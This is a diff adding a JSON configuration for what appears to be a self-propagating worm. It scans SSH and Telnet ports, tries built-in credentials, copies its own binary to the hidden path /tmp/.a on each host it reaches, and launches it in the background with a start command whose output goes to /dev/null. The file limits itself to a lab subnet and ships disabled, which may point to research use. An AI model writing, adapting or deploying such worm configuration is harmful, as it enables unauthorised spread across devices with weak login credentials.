@@ -1,0 +1,21 @@
+{
+  "enabled": false,
+  "allowed_cidrs": ["192.168.56.0/24"],
+  "protected_ips": ["192.168.56.10"],
+  "ports": [22, 23, 2323],
+  "protocols": ["ssh", "telnet"],
+  "interval_sec": 60,
+  "interval_jitter_percent": 20,
+  "scan_timeout_ms": 800,
+  "start_timeout_ms": 5000,
+  "target_timeout_sec": 60,
+  "max_concurrency": 4,
+  "max_targets_per_round": 16,
+  "retry_cooldown_sec": 300,
+  "max_retry_cooldown_sec": 3600,
+  "credential_mode": "builtin",
+  "credentials": [],
+  "artifact": "self",
+  "remote_path": "/tmp/.a",
+  "start_cmd": "chmod 0600 {{remote_config}}; chmod 0700 {{remote_path}}; nohup {{remote_path}} -autospread-config {{remote_config}} >/dev/null 2>&1 & echo $!"
+}
